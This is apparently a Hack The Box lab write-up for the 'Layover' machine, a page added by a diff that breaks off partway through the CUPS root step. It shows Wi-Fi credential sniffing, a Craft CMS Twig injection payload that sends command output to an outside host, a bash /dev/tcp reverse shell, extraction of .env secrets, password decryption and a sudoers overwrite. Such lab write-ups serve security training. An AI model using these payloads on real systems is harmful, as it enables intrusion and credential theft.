@@ -1,0 +1,446 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Layover (HTB Machines) | Ha1qal</title>
+<meta name="description" content="Sniffing open airport Wi-Fi, a Craft CMS RCE, decrypting an app credential, then CUPS to root.">
+<meta name="theme-color" content="#0d111c">
+<meta name="color-scheme" content="dark">
+<link rel="canonical" href="https://ha1qal.github.io/portfolio/writeups/htb-layover/">
+<meta property="og:type" content="article"><meta property="og:title" content="Layover (HTB Machines) | Ha1qal"><meta property="og:description" content="Sniffing open airport Wi-Fi, a Craft CMS RCE, decrypting an app credential, then CUPS to root."><meta property="og:image" content="https://ha1qal.github.io/portfolio/assets/og.jpg"><meta property="og:url" content="https://ha1qal.github.io/portfolio/writeups/htb-layover/">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="/portfolio/assets/icon.svg" type="image/svg+xml">
+<link rel="preload" href="/portfolio/assets/zen-maru-700.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/portfolio/assets/site.2d4c7321.css">
+<link rel="alternate" type="application/rss+xml" title="Ha1qal" href="/portfolio/feed.xml">
+<script src="/portfolio/assets/site.4e677d00.js" defer></script>
+<script type="speculationrules">{"prefetch":[{"where":{"href_matches":"/portfolio/*/"},"eagerness":"moderate"}]}</script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top"><nav aria-label="Main"><a class="brand" href="/portfolio/"><img src="/portfolio/assets/icon.svg" width="26" height="26" alt="">Ha1qal</a><a href="/portfolio/writeups/" aria-current="page">Writeups</a><a href="/portfolio/notes/">Notes</a><a href="/portfolio/about/">About</a></nav></header>
+<main id="main">
+<article class="wide"><header><p class="meta"><a href="/portfolio/writeups/#machines">HTB Machines</a></p><h1>Layover</h1><p class="lede">Sniffing open airport Wi-Fi, a Craft CMS RCE, decrypting an app credential, then CUPS to root.</p><p class="meta">Pentest<i></i><time datetime="2026-10-24">24 Oct 2026</time><i></i>6 min read</p></header>
+<details class="toc"><summary>On this page</summary><nav aria-label="On this page"><ol><li><a href="#overview">Overview</a></li><li><a href="#1-initial-access--airside-workstation">1. Initial Access — Airside Workstation</a></li><li><a href="#2-put-wlan3-into-monitor-mode">2. Put wlan3 into Monitor Mode</a></li><li><a href="#3-capture-airport-wi-fi-traffic">3. Capture Airport Wi-Fi Traffic</a></li><li><a href="#4-craft-cms-credential-reuse">4. Craft CMS Credential Reuse</a></li><li><a href="#5-craft-version-identification">5. Craft Version Identification</a></li><li><a href="#6-craft-cms-authenticated-rce">6. Craft CMS Authenticated RCE</a></li><li><a href="#7-reverse-shell">7. Reverse Shell</a></li><li><a href="#8-application-enumeration">8. Application Enumeration</a></li><li><a href="#9-dump-the-htb-airways-settings">9. Dump the HTB Airways Settings</a></li><li><a href="#10-decrypt-aporters-password">10. Decrypt aporter's Password</a></li><li><a href="#11-pivot-to-aporter">11. Pivot to aporter</a></li><li><a href="#12-privilege-escalation-enumeration">12. Privilege Escalation Enumeration</a></li><li><a href="#13-cups-local-root--cve-2026-34990">13. CUPS Local Root — CVE-2026-34990</a></li><li><a href="#14-root-flag">14. Root Flag</a></li><li><a href="#key-lessons">Key Lessons</a></li><li><a href="#final-attack-chain">Final Attack Chain</a></li></ol></nav></details><div class="prose">
+<h2 id="overview"><a href="#overview">Overview</a></h2>
+<p>Layover was a multi-stage Linux machine that combined wireless traffic analysis, Craft CMS exploitation, application credential recovery, and a local CUPS privilege-escalation vulnerability.</p>
+<p>The full attack chain was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Airside workstation
+        │
+        ├── Monitor open airport Wi-Fi
+        │
+        └── Capture plaintext HTTP credentials
+                    │
+                    ▼
+            jenny / Fl1ghtDeck2026!
+                    │
+                    ▼
+          Craft CMS Solo 5.9.8
+                    │
+                    ├── Authenticated CP access
+                    └── CVE-2026-31857
+                              │
+                              ▼
+                         www-data
+                              │
+                    Read Craft .env + DB
+                              │
+                    htbairways_settings
+                              │
+                 decryptByKey(security key)
+                              │
+                              ▼
+                 aporter / Skyp0rt_Relay!26
+                              │
+                              ▼
+                    CUPS 2.4.16
+                 CVE-2026-34990
+                              │
+                              ▼
+                            root</code></pre></div>
+<hr>
+<h2 id="1-initial-access--airside-workstation"><a href="#1-initial-access--airside-workstation">1. Initial Access — Airside Workstation</a></h2>
+<p>The starting host had two wireless interfaces:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>iw dev
+nmcli <span class="hljs-attr">-f</span> DEVICE,TYPE,STATE,CONNECTION device status
+nmcli device wifi list</code></pre></div>
+<p>The important result was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>wlan2  connected     HTB International WiFi
+wlan3  disconnected</code></pre></div>
+<p><code>wlan2</code> was already associated with:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>HTB International WiFi
+Channel 6</code></pre></div>
+<p>The second interface could therefore be dedicated to passive monitoring.</p>
+<hr>
+<h2 id="2-put-wlan3-into-monitor-mode"><a href="#2-put-wlan3-into-monitor-mode">2. Put <code>wlan3</code> into Monitor Mode</a></h2>
+<p>Initially, capturing on <code>wlan3</code> produced zero packets because it was still a managed interface.</p>
+<p>I changed it to monitor mode:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>nmcli dev disconnect wlan3 2&gt;/dev/null || <span class="hljs-literal">true</span>
+nmcli device <span class="hljs-built_in">set</span> wlan3 managed no
+
+ip <span class="hljs-built_in">link</span> <span class="hljs-built_in">set</span> wlan3 down
+iw dev wlan3 <span class="hljs-built_in">set</span> <span class="hljs-built_in">type</span> monitor
+ip <span class="hljs-built_in">link</span> <span class="hljs-built_in">set</span> wlan3 up
+
+iw dev wlan3 <span class="hljs-built_in">set</span> channel 6</code></pre></div>
+<p>Verification:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>iw dev wlan3 info</code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Interface wlan3
+    type monitor
+    channel 6 (2437 MHz)</code></pre></div>
+<p>A quick capture confirmed raw 802.11 traffic:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">timeout</span> 10 tcpdump <span class="hljs-attr">-i</span> wlan3 <span class="hljs-attr">-nn</span> <span class="hljs-attr">-e</span> <span class="hljs-attr">-c</span> 20</code></pre></div>
+<p>The important indicator was:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>link-type IEEE802_11_RADIO</code></pre></div>
+<hr>
+<h2 id="3-capture-airport-wi-fi-traffic"><a href="#3-capture-airport-wi-fi-traffic">3. Capture Airport Wi-Fi Traffic</a></h2>
+<p>I captured traffic on channel 6:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>tcpdump \
+  <span class="hljs-attr">-i</span> wlan3 \
+  <span class="hljs-attr">-nn</span> \
+  <span class="hljs-attr">-s0</span> \
+  <span class="hljs-attr">-w</span> channel6.pcap</code></pre></div>
+<p>The resulting capture contained HTTP traffic:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>tshark <span class="hljs-attr">-r</span> channel6.pcap <span class="hljs-attr">-q</span> <span class="hljs-attr">-z</span> io,phs</code></pre></div>
+<p>Relevant protocol hierarchy:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>http
+  urlencoded-form</code></pre></div>
+<p>I listed HTTP requests:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>tshark <span class="hljs-attr">-r</span> channel6.pcap \
+  <span class="hljs-attr">-Y</span> <span class="hljs-string">&#x27;http.request&#x27;</span> \
+  <span class="hljs-attr">-T</span> fields \
+  <span class="hljs-attr">-E</span> separator=<span class="hljs-string">&#x27;|&#x27;</span> \
+  <span class="hljs-attr">-e</span> frame.number \
+  <span class="hljs-attr">-e</span> wlan.sa \
+  <span class="hljs-attr">-e</span> wlan.da \
+  <span class="hljs-attr">-e</span> ip.src \
+  <span class="hljs-attr">-e</span> ip.dst \
+  <span class="hljs-attr">-e</span> http.request.method \
+  <span class="hljs-attr">-e</span> http.host \
+  <span class="hljs-attr">-e</span> http.request.uri</code></pre></div>
+<p>This revealed repeated requests to:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>POST portal.international.htb/miles/login.php</code></pre></div>
+<p>The POST form data could be extracted directly:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>tshark <span class="hljs-attr">-r</span> channel6.pcap \
+  <span class="hljs-attr">-Y</span> <span class="hljs-string">&#x27;http.request.method == &quot;POST&quot;&#x27;</span> \
+  <span class="hljs-attr">-T</span> fields \
+  <span class="hljs-attr">-E</span> separator=<span class="hljs-string">&#x27;|&#x27;</span> \
+  <span class="hljs-attr">-E</span> occurrence=a \
+  <span class="hljs-attr">-e</span> frame.number \
+  <span class="hljs-attr">-e</span> ip.src \
+  <span class="hljs-attr">-e</span> ip.dst \
+  <span class="hljs-attr">-e</span> http.host \
+  <span class="hljs-attr">-e</span> http.request.uri \
+  <span class="hljs-attr">-e</span> urlencoded-form.key \
+  <span class="hljs-attr">-e</span> urlencoded-form.value</code></pre></div>
+<p>This exposed plaintext credentials five times:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>username,password | jenny,Fl1ghtDeck2026!</code></pre></div>
+<p>Credentials recovered:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Username: jenny
+Password: Fl1ghtDeck2026!</code></pre></div>
+<hr>
+<h2 id="4-craft-cms-credential-reuse"><a href="#4-craft-cms-credential-reuse">4. Craft CMS Credential Reuse</a></h2>
+<p>The portal at:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>http://portal.international.htb/admin</code></pre></div>
+<p>was running Craft CMS.</p>
+<p>The Wi-Fi credential was reused successfully for the Craft control panel.</p>
+<p>One important detail was that Craft expected the field:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>loginName</code></pre></div>
+<p>rather than <code>username</code>.</p>
+<p>A clean curl login flow was:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>TARGET=<span class="hljs-string">&#x27;http://portal.international.htb&#x27;</span>
+USER=<span class="hljs-string">&#x27;jenny&#x27;</span>
+PASS=<span class="hljs-string">&#x27;Fl1ghtDeck2026!&#x27;</span>
+
+curl <span class="hljs-attr">-sS</span> \
+  <span class="hljs-attr">-c</span> /tmp/craft.jar \
+  <span class="hljs-string">&quot;<span class="hljs-variable">$TARGET</span>/admin/login&quot;</span> \
+  <span class="hljs-attr">-o</span> /tmp/login.html
+
+CSRF=$(
+  grep <span class="hljs-attr">-oP</span> <span class="hljs-string">&#x27;name=&quot;CRAFT_CSRF_TOKEN&quot; value=&quot;\K[^&quot;]+&#x27;</span> \
+  /tmp/login.html |
+  <span class="hljs-built_in">head</span> <span class="hljs-attr">-1</span>
+)</code></pre></div>
+<p>Then authenticate:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-sS</span> \
+  <span class="hljs-attr">-b</span> /tmp/craft.jar \
+  <span class="hljs-attr">-c</span> /tmp/craft.jar \
+  <span class="hljs-attr">-H</span> <span class="hljs-string">&#x27;Accept: application/json&#x27;</span> \
+  <span class="hljs-attr">-H</span> <span class="hljs-string">&#x27;X-Requested-With: XMLHttpRequest&#x27;</span> \
+  <span class="hljs-attr">-H</span> <span class="hljs-string">&quot;X-CSRF-Token: <span class="hljs-variable">$CSRF</span>&quot;</span> \
+  <span class="hljs-attr">-X</span> POST \
+  <span class="hljs-string">&quot;<span class="hljs-variable">$TARGET</span>/index.php?p=admin/actions/users/login&quot;</span> \
+  <span class="hljs-attr">--data-urlencode</span> <span class="hljs-string">&quot;CRAFT_CSRF_TOKEN=<span class="hljs-variable">$CSRF</span>&quot;</span> \
+  <span class="hljs-attr">--data-urlencode</span> <span class="hljs-string">&quot;loginName=<span class="hljs-variable">$USER</span>&quot;</span> \
+  <span class="hljs-attr">--data-urlencode</span> <span class="hljs-string">&quot;password=<span class="hljs-variable">$PASS</span>&quot;</span> \
+  <span class="hljs-attr">--data-urlencode</span> <span class="hljs-string">&quot;rememberMe=1&quot;</span></code></pre></div>
+<p>Session verification:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>curl <span class="hljs-attr">-sS</span> \
+  <span class="hljs-attr">-b</span> /tmp/craft.jar \
+  <span class="hljs-attr">-H</span> <span class="hljs-string">&#x27;Accept: application/json&#x27;</span> \
+  <span class="hljs-string">&quot;<span class="hljs-variable">$TARGET</span>/index.php?p=admin/actions/users/session-info&quot;</span></code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span>json</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-punctuation">{</span>
+    <span class="hljs-attr">&quot;isGuest&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-literal"><span class="hljs-keyword">false</span></span><span class="hljs-punctuation">,</span>
+    <span class="hljs-attr">&quot;id&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-number">2</span><span class="hljs-punctuation">,</span>
+    <span class="hljs-attr">&quot;username&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;jenny&quot;</span><span class="hljs-punctuation">,</span>
+    <span class="hljs-attr">&quot;email&quot;</span><span class="hljs-punctuation">:</span> <span class="hljs-string">&quot;jenny.crawford@htb-international.htb&quot;</span>
+<span class="hljs-punctuation">}</span></code></pre></div>
+<p>The Craft dashboard additionally showed that <code>jenny</code> was a normal non-administrator account.</p>
+<hr>
+<h2 id="5-craft-version-identification"><a href="#5-craft-version-identification">5. Craft Version Identification</a></h2>
+<p>Once authenticated, the control panel exposed the application information directly:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>PHP version              8.3.6
+OS version               Linux 6.8.0-142-generic
+Database                 MariaDB 10.11.14
+Craft edition &amp; version  Craft Solo 5.9.8
+Yii version              2.0.54
+Twig version             3.21.1
+Guzzle version           7.14.2</code></pre></div>
+<p>The custom application module was also visible:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>htbairways    modules\htbairways\Module</code></pre></div>
+<p>This eliminated the need to infer the Craft version from static assets.</p>
+<hr>
+<h2 id="6-craft-cms-authenticated-rce"><a href="#6-craft-cms-authenticated-rce">6. Craft CMS Authenticated RCE</a></h2>
+<p>I initially investigated CVE-2026-44011.</p>
+<p>The authenticated request reached the vulnerable endpoint but returned:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>HTTP/1.1 500 Internal Server Error
+
+{&quot;name&quot;:&quot;Exception&quot;,&quot;message&quot;:&quot;A server error occurred.&quot;,&quot;code&quot;:0}</code></pre></div>
+<p>Rather than repeatedly modifying that payload, I pivoted to a vulnerability that matched this exact version particularly well:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>CVE-2026-31857</code></pre></div>
+<p>Craft CMS <code>5.9.8</code> was the final vulnerable release before the fix in <code>5.9.9</code>.</p>
+<p>The vulnerability involved attacker-controlled <code>elementIds</code> being rendered through Twig in an unsafe context.</p>
+<p>A callback payload was built using a <code>RelatedToConditionRule</code>:</p>
+<div class="code"><div class="bar"><span>python</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">import</span> json
+
+twig = (
+    <span class="hljs-string">&quot;{{ [&#x27;curl -s http://10.13.37.182:8001/$(id|base64 -w0)&#x27;]&quot;</span>
+    <span class="hljs-string">&quot;|map(&#x27;system&#x27;)|join }}&quot;</span>
+)
+
+payload = {
+    <span class="hljs-string">&quot;elementType&quot;</span>: <span class="hljs-string">&quot;craft\\elements\\Category&quot;</span>,
+    <span class="hljs-string">&quot;siteId&quot;</span>: <span class="hljs-number">1</span>,
+    <span class="hljs-string">&quot;search&quot;</span>: <span class="hljs-string">&quot;&quot;</span>,
+    <span class="hljs-string">&quot;condition&quot;</span>: {
+        <span class="hljs-string">&quot;class&quot;</span>: <span class="hljs-string">&quot;craft\\elements\\conditions\\ElementCondition&quot;</span>,
+        <span class="hljs-string">&quot;elementType&quot;</span>: <span class="hljs-string">&quot;craft\\elements\\Category&quot;</span>,
+        <span class="hljs-string">&quot;conditionRules&quot;</span>: [
+            {
+                <span class="hljs-string">&quot;class&quot;</span>: <span class="hljs-string">&quot;craft\\elements\\conditions\\RelatedToConditionRule&quot;</span>,
+                <span class="hljs-string">&quot;elementType&quot;</span>: <span class="hljs-string">&quot;craft\\elements\\Entry&quot;</span>,
+                <span class="hljs-string">&quot;elementIds&quot;</span>: twig
+            }
+        ]
+    }
+}
+
+<span class="hljs-built_in">print</span>(json.<span class="hljs-title function_ invoke__">dumps</span>(payload))</code></pre></div>
+<p>The exploit was sent to:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>/admin/actions/element-search/search</code></pre></div>
+<p>with the authenticated cookies and CSRF token.</p>
+<p>Listener:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>nc <span class="hljs-attr">-lvnp</span> 8001</code></pre></div>
+<p>Successful callback:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Connection received on 10.13.37.10
+
+GET /dWlkPTMzKHd3dy1kYXRhKSBnaWQ9MzMod3d3LWRhdGEpIGdyb3Vwcz0zMyh3d3ctZGF0YSkK</code></pre></div>
+<p>Decoding the Base64 value showed:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre></div>
+<p>RCE confirmed.</p>
+<hr>
+<h2 id="7-reverse-shell"><a href="#7-reverse-shell">7. Reverse Shell</a></h2>
+<p>I changed the Twig command to:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>bash <span class="hljs-attr">-c</span> <span class="hljs-string">&#x27;bash -i &gt;&amp; /dev/tcp/10.13.37.182/4444 0&gt;&amp;1&#x27;</span></code></pre></div>
+<p>Listener:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>nc <span class="hljs-attr">-lvnp</span> 4444</code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>www-data@portal:~/portal/web$</code></pre></div>
+<p>Verification:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">id</span></code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre></div>
+<p>The shell could be upgraded with:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>python3 <span class="hljs-attr">-c</span> <span class="hljs-string">&#x27;import pty; pty.spawn(&quot;/bin/bash&quot;)&#x27;</span>
+<span class="hljs-built_in">export</span> TERM=xterm</code></pre></div>
+<hr>
+<h2 id="8-application-enumeration"><a href="#8-application-enumeration">8. Application Enumeration</a></h2>
+<p>The Craft installation lived at:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>/var/www/portal</code></pre></div>
+<p>The <code>.env</code> file contained:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>CRAFT_SECURITY_KEY=IGckihiFK64_lrSgJJ6QLkiPz-ow13Lr
+
+CRAFT_DB_DRIVER=mysql
+CRAFT_DB_SERVER=127.0.0.1
+CRAFT_DB_PORT=3306
+CRAFT_DB_DATABASE=craft
+CRAFT_DB_USER=craftuser
+CRAFT_DB_PASSWORD=CraftDB_pw_2026</code></pre></div>
+<p>The custom module consisted of:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>modules/htbairways/Module.php
+modules/htbairways/console/controllers/MilesController.php</code></pre></div>
+<p>Searching it:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>grep <span class="hljs-attr">-RniE</span> \
+<span class="hljs-string">&#x27;password|relay|smtp|encrypt|decrypt|credential&#x27;</span> \
+modules/htbairways</code></pre></div>
+<p>revealed that the application read SMTP relay settings from <code>htbairways_settings</code>.</p>
+<p>More importantly, its own source documented that <code>mailRelayPassword</code> was Base64-decoded and decrypted using Craft&#39;s site security key.</p>
+<hr>
+<h2 id="9-dump-the-htb-airways-settings"><a href="#9-dump-the-htb-airways-settings">9. Dump the HTB Airways Settings</a></h2>
+<p>Database access:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>mysql \
+  <span class="hljs-attr">-u</span> craftuser \
+  <span class="hljs-attr">-p</span><span class="hljs-string">&#x27;CraftDB_pw_2026&#x27;</span> \
+  craft</code></pre></div>
+<p>Query:</p>
+<div class="code"><div class="bar"><span>sql</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-keyword">SELECT</span> <span class="hljs-operator">*</span> <span class="hljs-keyword">FROM</span> htbairways_settings;</code></pre></div>
+<p>Relevant values:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>mailRelayHost      mail.htbairways.htb
+mailRelayPort      587
+mailRelayUser      aporter
+mailRelayPassword  &lt;encrypted blob&gt;</code></pre></div>
+<hr>
+<h2 id="10-decrypt-aporters-password"><a href="#10-decrypt-aporters-password">10. Decrypt <code>aporter</code>&#39;s Password</a></h2>
+<p>The module performed effectively:</p>
+<div class="code"><div class="bar"><span>php</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-title class_">Craft</span>::<span class="hljs-variable">$app</span>-&gt;<span class="hljs-title function_ invoke__">getSecurity</span>()
+    -&gt;<span class="hljs-title function_ invoke__">decryptByKey</span>(
+        <span class="hljs-title function_ invoke__">base64_decode</span>(<span class="hljs-variable">$kv</span>[<span class="hljs-string">&#x27;mailRelayPassword&#x27;</span>]),
+        <span class="hljs-variable">$securityKey</span>
+    );</code></pre></div>
+<p>I reproduced this using Yii.</p>
+<div class="code"><div class="bar"><span>php</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-meta">&lt;?php</span>
+
+<span class="hljs-keyword">require</span> <span class="hljs-string">&#x27;/var/www/portal/vendor/autoload.php&#x27;</span>;
+<span class="hljs-keyword">require</span> <span class="hljs-string">&#x27;/var/www/portal/vendor/yiisoft/yii2/Yii.php&#x27;</span>;
+
+<span class="hljs-title class_">Yii</span>::<span class="hljs-variable">$container</span> = <span class="hljs-keyword">new</span> yii\di\<span class="hljs-title function_ invoke__">Container</span>();
+
+<span class="hljs-variable">$dotenv</span> = <span class="hljs-title class_">Dotenv\Dotenv</span>::<span class="hljs-title function_ invoke__">createImmutable</span>(<span class="hljs-string">&#x27;/var/www/portal&#x27;</span>);
+<span class="hljs-variable">$dotenv</span>-&gt;<span class="hljs-title function_ invoke__">load</span>();
+
+<span class="hljs-variable">$security</span> = <span class="hljs-keyword">new</span> yii\base\<span class="hljs-title function_ invoke__">Security</span>();
+
+<span class="hljs-variable">$encrypted</span> = <span class="hljs-string">&#x27;ENCRYPTED_VALUE_FROM_DATABASE&#x27;</span>;
+
+<span class="hljs-variable">$key</span> = <span class="hljs-variable">$_ENV</span>[<span class="hljs-string">&#x27;CRAFT_SECURITY_KEY&#x27;</span>];
+
+<span class="hljs-variable">$pass</span> = <span class="hljs-variable">$security</span>-&gt;<span class="hljs-title function_ invoke__">decryptByKey</span>(
+    <span class="hljs-title function_ invoke__">base64_decode</span>(<span class="hljs-variable">$encrypted</span>),
+    <span class="hljs-variable">$key</span>
+);
+
+<span class="hljs-keyword">echo</span> <span class="hljs-string">&quot;Pass: &quot;</span> . <span class="hljs-variable">$pass</span> . PHP_EOL;</code></pre></div>
+<p>Running the decryptor returned:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Pass: Skyp0rt_Relay!26</code></pre></div>
+<p>Credentials:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>aporter : Skyp0rt_Relay!26</code></pre></div>
+<hr>
+<h2 id="11-pivot-to-aporter"><a href="#11-pivot-to-aporter">11. Pivot to <code>aporter</code></a></h2>
+<p>From the <code>www-data</code> shell:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>su - aporter</code></pre></div>
+<p>Password:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Skyp0rt_Relay!26</code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">id</span></code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>uid=1001(aporter) gid=1001(aporter) groups=1001(aporter)</code></pre></div>
+<p>At this stage the user account was compromised.</p>
+<hr>
+<h2 id="12-privilege-escalation-enumeration"><a href="#12-privilege-escalation-enumeration">12. Privilege Escalation Enumeration</a></h2>
+<p><code>aporter</code> had no sudo permissions:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">sudo</span> <span class="hljs-attr">-l</span></code></pre></div>
+<p>Result:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>Sorry, user aporter may not run sudo on portal.</code></pre></div>
+<p>However, CUPS immediately stood out:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>cups-config <span class="hljs-attr">--version</span></code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>2.4.16</code></pre></div>
+<p>The CUPS scheduler was running:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>lpstat <span class="hljs-attr">-r</span></code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>scheduler is running</code></pre></div>
+<p>The UNIX socket permissions were:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code><span class="hljs-built_in">ls</span> <span class="hljs-attr">-la</span> /run/cups/cups.sock</code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>srwxrwxrwx 1 root root ... /run/cups/cups.sock</code></pre></div>
+<p>And <code>cupsd</code> itself ran as root:</p>
+<div class="code"><div class="bar"><span>bash</span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>ps aux | grep <span class="hljs-string">&#x27;[c]upsd&#x27;</span></code></pre></div>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>root ... /usr/sbin/cupsd -f</code></pre></div>
+<p>This matched:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>CVE-2026-34990</code></pre></div>
+<p>in CUPS 2.4.16.</p>
+<hr>
+<h2 id="13-cups-local-root--cve-2026-34990"><a href="#13-cups-local-root--cve-2026-34990">13. CUPS Local Root — CVE-2026-34990</a></h2>
+<p>The vulnerability allowed an unprivileged local user to obtain a reusable CUPS <code>Local</code> authorization token and exploit printer configuration handling to preserve a malicious:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>file:///...</code></pre></div>
+<p>destination.</p>
+<p>Printing to that queue caused <code>cupsd</code>, running as root, to overwrite the chosen file.</p>
+<p>The exploit targeted:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>/etc/sudoers.d/</code></pre></div>
+<p>with a line equivalent to:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>aporter ALL=(ALL) NOPASSWD: ALL</code></pre></div>
+<p>The PoC first created a fake local IPP service and caused CUPS to authenticate to it.</p>
+<p>Successful token capture:</p>
+<div class="code"><div class="bar"><span></span><button type="button" hidden>Copy</button></div><pre tabindex="0"><code>[+] captured Local token:
+855E61F9F51C71F30C321A89EF5CFC66</code></pre></div>
+<p>The exploit then started the <code>file://</code> persistence race:</p>
